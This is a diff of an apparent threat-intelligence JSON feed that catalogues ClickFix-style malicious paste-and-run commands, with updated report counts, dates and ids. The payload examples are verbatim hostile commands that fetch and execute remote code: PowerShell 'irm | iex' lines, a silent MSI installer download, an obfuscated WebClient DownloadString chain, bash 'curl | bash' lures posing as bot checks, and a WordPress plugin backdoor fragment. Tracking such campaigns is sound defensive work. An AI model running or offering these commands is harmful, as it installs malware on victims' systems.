@@ -190,13 +190,11 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 65,
-    "ReportCount": 65,
-    "FirstSeen": "2026-11-24T18:48:07.730000+00:00",
+    "DistinctPayloadCount": 63,
+    "ReportCount": 63,
+    "FirstSeen": "2026-11-24T19:02:44.216000+00:00",
     "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
-      "cmwv1s4cm0azn0nmlkv8b9b53",
-      "cmwv1x36l0b8l0nmlxoggkbf7",
       "cmwv2awoh0c040nmlb3t1x1r7",
       "cmwv2bev40c1c0nmlp2nfzdw7",
       "cmwv6el320ed70nmlujb2l3l4",
@@ -312,14 +310,12 @@
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/b2c44d0232aedd18')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/ca3229b1985ab5e5')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/gabo58lfmx/e47acd3c810cfbb1')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/ki9ao4wpdn/3d32e71b41be6ac2')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/8100c381816daa56')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/sw1la1x22k/c06143360118595d')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/1bc76e55aa259b71')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/6da752f480b0c5f8')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/wp/ed4b09c0e61090d0')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3d1913df07e3f332')|iex",
-      "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/3f5a6d13ba8f4f3d')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/6e127be45e3ae0a7')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/6e377c27970e7c39')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/96a5a2fe13040cc4')|iex",
@@ -373,11 +369,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 9,
-    "ReportCount": 59,
-    "FirstSeen": "2026-11-24T18:47:12.299000+00:00",
-    "LastSeen": "2026-12-01T16:57:30.819000+00:00",
+    "ReportCount": 60,
+    "FirstSeen": "2026-11-24T19:04:14.960000+00:00",
+    "LastSeen": "2026-12-01T19:01:02.473000+00:00",
     "ReportIds": [
-      "cmwv1qxno0ayg0nmlh2cufokm",
       "cmwv2cuv40c5y0nmllc3forq5",
       "cmwv2dt510c780nmllwpk3z4p",
       "cmwv38c020d1b0nmloakqhl75",
@@ -435,7 +430,9 @@
       "cmx35bba20wca0omld1aabxsg",
       "cmx3ca3mm0wio0omlrpmrn166",
       "cmx3cbhnf0wla0omli30oi4ec",
-      "cmx4xwtx101rt0omlt2kxoc9j"
+      "cmx4xwtx101rt0omlt2kxoc9j",
+      "cmx528h9p01sz0omlbgs16gna",
+      "cmx52bosg01ur0oml5vggjshu"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
@@ -693,20 +690,6 @@
     ]
   },
   {
-    "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-24T18:46:02.559000+00:00",
-    "LastSeen": "2026-11-24T20:34:31.079000+00:00",
-    "ReportIds": [
-      "cmwv1pfr90awr0nmllw1gkrif",
-      "cmwv5kxqk0djg0nmlm8i882tp"
-    ],
-    "PayloadExamples": [
-      "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
-    ]
-  },
-  {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
     "ReportCount": 2,
@@ -734,6 +717,19 @@
     ]
   },
   {
+    "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-11-24T20:34:31.079000+00:00",
+    "LastSeen": "2026-11-24T20:34:31.079000+00:00",
+    "ReportIds": [
+      "cmwv5kxqk0djg0nmlm8i882tp"
+    ],
+    "PayloadExamples": [
+      "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://undatepu[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
     "Pattern": "$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...101, 108, 108, 46, 101, 120, 101, 32, 45, 119, 32, 104, 32, 45, 110, 111, 112, 32, 45, 99, 32], // powershell.exe -w h -nop -c [34, 36, 107, 104, 61, 39, 104, 116, 116, 112, 39, 43, 39, 115, 39, 59], // \"$kh='htt...\n...a) { window.clipboardData.setData('Text', command); } }); <!-- clickfix-observer-corpus --> powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/';\"$c='cVG'+'vQi'+'o6'+'.txt'...\n...Net.','Web','Client';\"$rf=New-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression $kj\" powershell.exe -w h -nop -c powershell.exe -w h -nop -c \"$kh='http'+'s';\"$b=':'+'//'+'alababababa'+'.'+'cloud'+'/'...\n...w-Object ($i);$kj=$rf.('Download'+'String')($om);Invoke-Expression",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -757,6 +753,19 @@
     ],
     "PayloadExamples": [
       "...' \"' + escapeCmdExeQuotedArg(APPS_SCRIPT_URL) + '\"'; // Wrap in cmd.exe /c \"...\" with CMD-style doubled quotes so paste works // in both CMD and PowerShell..."
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix.artoftheseas.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T19:01:08.401000+00:00",
+    "LastSeen": "2026-12-01T19:01:08.401000+00:00",
+    "ReportIds": [
+      "cmx52btce01vg0omlm96301nj"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix[.]artoftheseas[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
@@ -809,6 +818,19 @@
     ],
     "PayloadExamples": [
       "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'o98n39wi[.]aafilangkat[.]org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
+    ]
+  },
+  {
+    "Pattern": "Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=...",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-01T19:00:27.751000+00:00",
+    "LastSeen": "2026-12-01T19:00:27.751000+00:00",
+    "ReportIds": [
+      "cmx52axzo01u50omlmia7z263"
+    ],
+    "PayloadExamples": [
+      "Hex/obfuscated IP delivery: ...adding-top: 0px;\">// 8r_p0 if(!defined('ABSPATH'))return; $cfg=array( 'stub'=>'/mnt/web013/e1/58/51191458/htdocs/STRATO-apps/wordpress_01/app/wp-content/plugins/hseo/hseo.php', 'ctrl'=>'// 8r_p0', 'vis'=..."
     ]
   },
   {
